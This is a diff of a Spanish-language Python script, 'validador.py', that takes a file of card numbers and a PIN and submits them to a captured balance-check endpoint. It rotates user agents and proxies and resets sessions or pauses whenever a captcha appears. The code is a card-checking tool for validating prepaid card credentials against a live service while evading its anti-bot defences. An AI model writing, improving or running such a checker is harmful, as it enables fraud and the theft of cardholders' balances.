@@ -9,13 +9,13 @@ import random
 import re
 import sys
 import time
-from urllib.parse import urlparse
 
 import transporte
 
 FORMA = "/data/psc-endpoint.json"
 SALIDA = "/data/psc-resultados.jsonl"
-UA_BASE = "Mozilla/5.0 (Linux; Android 14; SM-S918B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/{} Mobile Safari/537.36"
+UA_BASE = ("Mozilla/5.0 (Linux; Android 14; SM-S918B) AppleWebKit/537.36 "
+           "(KHTML, like Gecko) Chrome/{} Mobile Safari/537.36")
 VERSIONES = ["131.0.0.0", "130.0.0.0", "129.0.0.0", "128.0.0.0"]
 
 CAPTCHA = re.compile(r"captcha|recaptcha|hcaptcha|turnstile|no soy un robot", re.I)
@@ -69,7 +69,7 @@ def consultar(card, pin, sesion, forma):
     cab["User-Agent"] = sesion.ua
     cab.pop("Content-Length", None)
     cab.pop("Host", None)
-    cuerpo = forma.get("cuerpo") or ""
+    cuerpo = (forma.get("cuerpo") or "")
     cuerpo = cuerpo.replace("0000000000000000", card).replace("0000", pin)
 
     if forma.get("metodo", "GET").upper() == "GET":
@@ -88,8 +88,9 @@ def cargar_forma():
         raise SystemExit("falta /data/psc-endpoint.json: ejecuta antes descubrir.py")
     with open(FORMA, encoding="utf-8") as f:
         datos = json.load(f)
-    utiles = [c for c in datos.get("capturas", []) if "saldo" in c["url"].lower()
-              or "card" in c["url"].lower() or "balance" in c["url"].lower()]
+    utiles = [c for c in datos.get("capturas", [])
+              if "saldo" in c["url"].lower() or "card" in c["url"].lower()
+              or "balance" in c["url"].lower()]
     if not utiles:
         utiles = [c for c in datos.get("capturas", []) if c.get("metodo") == "POST"]
     if not utiles:
@@ -119,17 +120,18 @@ def anotar(registro):
 def main():
     if len(sys.argv) < 2:
         raise SystemExit("uso: validador.py tarjetas.txt [--lote 8] [--pausa 3.5]")
-    archivo = sys.argv[1]
+    with open(sys.argv[1], encoding="utf-8") as f:
+        tarjetas = [l.strip() for l in f if l.strip()]
+
     tope = int(arg("--lote", "8"))
     pausa = float(arg("--pausa", "3.5"))
     proxy = arg("--proxy", None)
+    pin = arg("--pin", "0000")
 
     forma = cargar_forma()
     hechas = ya_hechas()
-    with open(archivo, encoding="utf-8") as f:
-        tarjetas = [l.strip() for l in f if l.strip()]
     tarjetas = [t for t in tarjetas if t not in hechas]
-    print(f"{len(tarjetas)} pendientes de {len(tarjetas) + len(hechas)}")
+    print(f"{len(tarjetas)} pendientes")
 
     sesion = Sesion(proxy)
     pendiente = None
@@ -139,7 +141,6 @@ def main():
     while i < len(tarjetas) or pendiente:
         card = pendiente or tarjetas[i]
         pendiente = None
-        pin = arg("--pin", "0000")
 
         if sesion.gastada():
             sesion = Sesion(proxy)
@@ -152,7 +153,7 @@ def main():
             captchas += 1
             sesion = Sesion(proxy)
             if captchas >= 2:
-                print("dos captchas seguidos: pausa de 300 s")
+                print("dos captchas seguidos: pausa 300 s")
                 time.sleep(300)
                 captchas = 0
             else:
